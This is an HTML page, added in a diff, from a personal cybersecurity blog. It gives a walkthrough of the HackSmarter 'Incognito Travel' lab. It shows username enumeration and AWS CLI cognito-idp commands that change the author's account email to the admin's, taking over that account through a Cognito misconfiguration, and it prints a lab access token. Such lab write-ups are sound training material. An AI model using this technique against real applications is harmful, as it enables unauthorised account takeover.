@@ -1,0 +1,336 @@
+<!DOCTYPE html>
+<html lang="ro-ro">
+<head><meta charset="utf-8">
+<meta http-equiv="content-type" content="text/html">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title itemprop="name">HackSmarte - Incognito Trave | Cyber Blog-ul lui Novac</title>
+<meta property="og:title" content="HackSmarte - Incognito Trave | Cyber Blog-ul lui Novac" />
+<meta name="twitter:title" content="HackSmarte - Incognito Trave | Cyber Blog-ul lui Novac" />
+<meta itemprop="name" content="HackSmarte - Incognito Trave | Cyber Blog-ul lui Novac" />
+<meta name="application-name" content="HackSmarte - Incognito Trave | Cyber Blog-ul lui Novac" />
+<meta property="og:site_name" content="" />
+
+<meta name="description" content="">
+<meta itemprop="description" content="" />
+<meta property="og:description" content="" />
+<meta name="twitter:description" content="" />
+
+<meta property="og:locale" content="ro-ro" />
+<meta name="language" content="ro-ro" />
+
+  <link rel="alternate" hreflang="en" href="https://novaclearnscyber.github.io/blog/posts/hacksmarte---incognito-trave/" title="" />
+
+
+
+
+
+    
+    
+    
+
+    <meta property="og:type" content="article" />
+    <meta property="og:article:published_time" content=2026-12-03T13:51:27Z />
+    <meta property="article:published_time" content=2026-12-03T13:51:27Z />
+    <meta property="og:url" content="https://novaclearnscyber.github.io/blog/posts/hacksmarte---incognito-trave/" />
+
+    
+
+    
+
+    <script defer type="application/ld+json">
+    {
+        "@context": "http://schema.org",
+        "@type": "Article",
+        "headline": "HackSmarte - Incognito Trave",
+        "author": {
+        "@type": "Person",
+        "name": ""
+        },
+        "datePublished": "2026-12-03",
+        "description": "",
+        "wordCount":  337 ,
+        "mainEntityOfPage": "True",
+        "dateModified": "2026-12-03",
+        "image": {
+        "@type": "imageObject",
+        "url": ""
+        },
+        "publisher": {
+        "@type": "Organization",
+        "name": "Cyber Blog-ul lui Novac"
+        }
+    }
+    </script>
+
+
+<meta name="generator" content="Hugo 0.161.1">
+
+    
+    <meta property="og:url" content="https://novaclearnscyber.github.io/blog/posts/hacksmarte---incognito-trave/">
+  <meta property="og:site_name" content="Cyber Blog-ul lui Novac">
+  <meta property="og:title" content="HackSmarte - Incognito Trave">
+  <meta property="og:description" content="link:https://www.hacksmarter.org/courses/10115bdd-ca15-49c4-b34c-670645fc55ab/take/incognito-travel
+desc :
+Incognito Travel is rolling out a new authentication process for their flagship travel application. Before deploying to production, they have contracted Hack Smarter to rigorously test the new authentication flow. The target application leverages Amazon Cognito to handle its identity and access management. Can you take over the admin&#39;s account? we have a url for the initial access
+inspecting the url we see the following :
+we get a user email address already , cool
+we can see that cory@hacksmarter.hsm is a legit username , according to the error messages
+we can create an account by pressing Request Access
+also very important when we create the account , dont forget the password
+we can see to tokens inside the Application tab.
+we can observe that the app uses AWS cognito , which is a aws sercive that handles users creating accounts ,log in , permissions and stuff like that.
+It is quite complex behind this but it is out of the lab scope , for know we have to know that it has two main parts:User Pools and Identity Pools.">
+  <meta property="og:locale" content="ro_ro">
+  <meta property="og:type" content="article">
+    <meta property="article:section" content="posts">
+    <meta property="article:published_time" content="2026-12-03T13:51:27+00:00">
+    <meta property="article:modified_time" content="2026-12-03T14:26:02+00:00">
+    <meta property="article:tag" content="Note">
+    <meta property="article:tag" content="Journal">
+    <meta property="article:tag" content="Cyber">
+    <meta property="article:tag" content="CyberStuff">
+    <meta property="article:tag" content="Hacksmarter">
+
+
+    
+    
+  <meta name="twitter:card" content="summary">
+  <meta name="twitter:title" content="HackSmarte - Incognito Trave">
+  <meta name="twitter:description" content="link:https://www.hacksmarter.org/courses/10115bdd-ca15-49c4-b34c-670645fc55ab/take/incognito-travel
+desc :
+Incognito Travel is rolling out a new authentication process for their flagship travel application. Before deploying to production, they have contracted Hack Smarter to rigorously test the new authentication flow. The target application leverages Amazon Cognito to handle its identity and access management. Can you take over the admin&#39;s account? we have a url for the initial access
+inspecting the url we see the following :
+we get a user email address already , cool
+we can see that cory@hacksmarter.hsm is a legit username , according to the error messages
+we can create an account by pressing Request Access
+also very important when we create the account , dont forget the password
+we can see to tokens inside the Application tab.
+we can observe that the app uses AWS cognito , which is a aws sercive that handles users creating accounts ,log in , permissions and stuff like that.
+It is quite complex behind this but it is out of the lab scope , for know we have to know that it has two main parts:User Pools and Identity Pools.">
+
+
+    
+
+    <link rel="canonical" href="https://novaclearnscyber.github.io/blog/posts/hacksmarte---incognito-trave/">
+    <link href="/blog/style.min.e390ba7da26222f4dc42a349955d76dbbe44e5ce2535a43de5a70633a0a9ec3c.css" rel="stylesheet">
+    <link href="/blog/code-highlight.min.706d31975fec544a864cb7f0d847a73ea55ca1df91bf495fd12a177138d807cf.css" rel="stylesheet">
+
+    
+    <link rel="apple-touch-icon" sizes="180x180" href="/blog/icons/apple-touch-icon.png">
+    <link rel="icon" type="image/png" sizes="32x32" href="/blog/icons/favicon-32x32.png">
+    <link rel="icon" type="image/png" sizes="16x16" href="/blog/icons/favicon-16x16.png">
+    <link rel="mask-icon" href="/blog/icons/safari-pinned-tab.svg">
+    <link rel="shortcut icon" href="/blog/favicon.ico">
+
+
+
+
+<link rel="manifest" href="https://novaclearnscyber.github.io/blog/site.webmanifest">
+
+<meta name="msapplication-config" content="/blog/browserconfig.xml">
+<meta name="msapplication-TileColor" content="#2d89ef">
+<meta name="theme-color" content="#434648">
+    <meta name="color-scheme" content="light dark">
+
+    
+    <link rel="icon" type="image/svg+xml" href="/blog/icons/favicon.svg">
+
+    
+    
+    
+      
+<link rel="icon" type="image/png" href="/favicon.png">
+<link rel="shortcut icon" href="/favicon.png">
+    
+</head>
+
+
+<body>
+    <div class="navbar" role="navigation">
+    <nav class="menu" aria-label="Main Navigation">
+        <a href="https://novaclearnscyber.github.io/blog/" class="logo">
+            <svg xmlns="http://www.w3.org/2000/svg" width="25" height="25" 
+viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" 
+stroke-linejoin="round" class="feather feather-home">
+<title></title>
+<path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"></path>
+<polyline points="9 22 9 12 15 12 15 22"></polyline>
+</svg>
+        </a>
+        <input type="checkbox" id="menu-trigger" class="menu-trigger" />
+        <label for="menu-trigger">
+            <span class="menu-icon">
+                <svg xmlns="http://www.w3.org/2000/svg" width="25" height="25" stroke="currentColor" fill="none" viewBox="0 0 14 14"><title>Menu</title><path stroke-linecap="round" stroke-linejoin="round" d="M10.595 7L3.40726 7"></path><path stroke-linecap="round" stroke-linejoin="round" d="M10.5096 3.51488L3.49301 3.51488"></path><path stroke-linecap="round" stroke-linejoin="round" d="M10.5096 10.4851H3.49301"></path><path stroke-linecap="round" stroke-linejoin="round" d="M0.5 12.5V1.5C0.5 0.947715 0.947715 0.5 1.5 0.5H12.5C13.0523 0.5 13.5 0.947715 13.5 1.5V12.5C13.5 13.0523 13.0523 13.5 12.5 13.5H1.5C0.947715 13.5 0.5 13.0523 0.5 12.5Z"></path></svg>
+            </span>
+        </label>
+
+        <div class="trigger">
+            <ul class="trigger-container">
+                
+                
+                <li>
+                    <a class="menu-link " href="/blog/categories/">
+                        Categories
+                    </a>
+                    
+                </li>
+                
+                <li class="menu-separator">
+                    <span>|</span>
+                </li>
+                
+                
+            </ul>
+            
+        </div>
+    </nav>
+</div>
+
+    <style>
+        .custom-banner {
+            width: 100%;
+
+            height: {
+                    {
+                    .Site.Params.banner_height | default "300px"
+                }
+            }
+
+            ;
+            overflow: hidden;
+            position: relative;
+        }
+
+        @media (max-width: 768px) {
+            .custom-banner {
+                height: 200px !important;
+                 
+            }
+        }
+    </style>
+
+    
+    <div class="custom-banner">
+        <div
+            style="background-image: url('https://novaclearnscyber.github.io/blog/siteBackcopy.png'); width: 100%; height: 100%; background-size: cover; background-position: center;">
+        </div>
+    </div>
+    
+
+    <div id="content">
+        
+<div class="wrapper post">
+    <main class="page-content" aria-label="Content">
+        <article>
+            <header class="header">
+                <h1 class="header-title">HackSmarte - Incognito Trave</h1>
+                
+                
+                
+                <div class="post-meta">
+                    <time datetime="2026-12-03T13:51:27&#43;00:00" itemprop="datePublished"> 3 dec. 2026 </time>
+                </div>
+                
+            </header>
+            
+            <div class="page-content">
+                <p>link:https://www.hacksmarter.org/courses/10115bdd-ca15-49c4-b34c-670645fc55ab/take/incognito-travel</p>
+<p>desc :</p>
+<pre tabindex="0"><code> Incognito Travel is rolling out a new authentication process for their flagship travel application. Before deploying to production, they have contracted Hack Smarter to rigorously test the new authentication flow. The target application leverages Amazon Cognito to handle its identity and access management.
+
+Can you take over the admin&#39;s account?
+</code></pre><p>we have a url for the initial access<br>
+inspecting the url we see the following :<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261203155305.png" alt="">
+<br>
+we get a user email address already , cool<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261203155439.png" alt="">
+<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261203155543.png" alt="">
+<br>
+we can see that <a href="mailto:cory@hacksmarter.hsm">cory@hacksmarter.hsm</a> is a legit username , according to the error messages<br>
+we can create an account by pressing <code>Request Access</code><br>
+also very important when we create the account , dont forget the password<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261203155735.png" alt="">
+<br>
+we can see to tokens inside the Application tab.<br>
+we can observe that the app uses AWS cognito , which is a aws sercive that handles users creating accounts ,log in , permissions and stuff like that.<br>
+It is quite complex behind this but it is out of the lab scope , for know we have to know that it has two main parts:User Pools and Identity Pools.</p>
+<p>As any other service , it can also be misconfigured as presented in this article :<br>
+<a href="https://www.cobalt.io/blog/full-account-takeover-via-aws-cognito-misconfiguration">https://www.cobalt.io/blog/full-account-takeover-via-aws-cognito-misconfiguration</a></p>
+<p>We will follow the steps provided here for this exploatation .</p>
+<p>Next, we retrieve the user&rsquo;s information from AWS Cognito.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ aws cognito-idp get-user --region us-east-1 --access-token eyJraWQiOiJERmZuc0JzZklxc05DTjV6V0d6TldQOU1yNU44WHIwRGd5Ky9QTjh2R1pBPSIsImFsZyI6IlJTMjU2In0.eyJzdWIiOiI5NDE4MTQwOC1iMGExLTcwNGEtNjkyOS01MWQzNGEwZjIwZDQiLCJhbXIiOlsicHdkIl0sImlzcyI6Imh0dHBzOi8vY29nbml0by1pZHAudXMtZWFzdC0xLmFtYXpvbmF3cy5jb20vdXMtZWFzdC0xXzEzMmUxUzRzbCIsImNsaWVudF9pZCI6IjZnbnNvb244cjZqbXRxNGVrbnUyZW1mbWxlIiwib3JpZ2luX2p0aSI6ImQ0NTk3YTE0LWM3NmUtNGZhOC1hZDJmLTRiMjU4ZmUwYTcyNyIsImFjciI6InVybjpjb2duaXRvOmxvYToxIiwiZXZlbnRfaWQiOiI1MWUwZmE4YS1jNWY1LTRmY2ItOTU1ZC1jNDcwYTRkNThlMzEiLCJ0b2tlbl91c2UiOiJhY2Nlc3MiLCJzY29wZSI6ImF3cy5jb2duaXRvLnNpZ25pbi51c2VyLmFkbWluIiwiYXV0aF90aW1lIjoxNzk2MzA2MTk3LCJleHAiOjE3OTYzMDk3OTcsImlhdCI6MTc5NjMwNjE5OCwianRpIjoiZTE1NDhmYjYtMjJmMi00MDQxLTg1YzMtY2Q3NjUzZTlkZmI3IiwidXNlcm5hbWUiOiI5NDE4MTQwOC1iMGExLTcwNGEtNjkyOS01MWQzNGEwZjIwZDQifQ.KsQHlMItv_68iYxG1FXeHtC0oUCWzGrwzpnT4LgO8Nv0j4eGVAalwrhmqus-Qr8jUBnqQBa9QmCarrsiEV3S_QPuAEUcySmG9tcbfWsHqcKC8EkLXmfitWoAbZpxvqa6zblw5l-fbv3A55R6LJNuwkSXlk7RNLd-DQhvmmwgBBNrK5VmvEIuVycHi8UcgjEn6CtNgzpKzq-9GcEzT4ph4V-eZQYtGUetZMGdF1Didzox5C09k9GiwPavI3fGjJmYMxuiiefAIqVAMIZ2QMITnGdPImCihrq0lTG3zyhFiQpkgOEUjcaAZu38rH6bHp1mXuWzbLcVbOR5fmWAtJci6w
+</span></span><span style="display:flex;"><span><span style="color:#f92672">{</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;Username&#34;</span>: <span style="color:#e6db74">&#34;94181408-b0a1-704a-6929-51d34a0f20d4&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;UserAttributes&#34;</span>: <span style="color:#f92672">[</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">{</span>
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;Name&#34;</span>: <span style="color:#e6db74">&#34;email&#34;</span>,
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;Value&#34;</span>: <span style="color:#e6db74">&#34;someRandomAccount@gmail.com&#34;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">}</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">{</span>
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;Name&#34;</span>: <span style="color:#e6db74">&#34;sub&#34;</span>,
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;Value&#34;</span>: <span style="color:#e6db74">&#34;94181408-b0a1-704a-6929-51d34a0f20d4&#34;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">}</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
+</span></span></code></pre></div><p>now we will set Cory account password to our account password ,</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ aws cognito-idp update-user-attributes <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--region us-east-1 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--access-token $TOKEN <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--user-attributes Name<span style="color:#f92672">=</span>email,Value<span style="color:#f92672">=</span>Cory@hacksmarter.hsm
+</span></span><span style="display:flex;"><span><span style="color:#f92672">{</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;CodeDeliveryDetailsList&#34;</span>: <span style="color:#f92672">[</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">{</span>
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;Destination&#34;</span>: <span style="color:#e6db74">&#34;C***@h***&#34;</span>,
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;DeliveryMedium&#34;</span>: <span style="color:#e6db74">&#34;EMAIL&#34;</span>,
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;AttributeName&#34;</span>: <span style="color:#e6db74">&#34;email&#34;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">}</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
+</span></span></code></pre></div><p>now to check it</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ aws cognito-idp get-user --region us-east-1 --access-token $TOKEN
+</span></span><span style="display:flex;"><span><span style="color:#f92672">{</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;Username&#34;</span>: <span style="color:#e6db74">&#34;94181408-b0a1-704a-6929-51d34a0f20d4&#34;</span>,
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;UserAttributes&#34;</span>: <span style="color:#f92672">[</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">{</span>
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;Name&#34;</span>: <span style="color:#e6db74">&#34;email&#34;</span>,
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;Value&#34;</span>: <span style="color:#e6db74">&#34;Cory@hacksmarter.hsm&#34;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">}</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">{</span>
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;Name&#34;</span>: <span style="color:#e6db74">&#34;sub&#34;</span>,
+</span></span><span style="display:flex;"><span>            <span style="color:#e6db74">&#34;Value&#34;</span>: <span style="color:#e6db74">&#34;94181408-b0a1-704a-6929-51d34a0f20d4&#34;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">}</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
+</span></span></code></pre></div><p>and we can log in with into cory account with our password</p>
+<p><img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261203162323.png" alt="">
+<br>
+and we got the flag<br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261203162555.png" alt="">
+<br>
+done</p>
+
+            </div>
+        </article></main>
+</div>
+
+    </div>
+    <footer class="footer">
+    <span class="footer_item"> </span>
+    &nbsp;
+
+    <div class="footer_social-icons">
+</div>
+    <small class="footer_copyright">
+        © 2026 .
+        
+    </small>
+</footer>
+</body>
+
+</html>
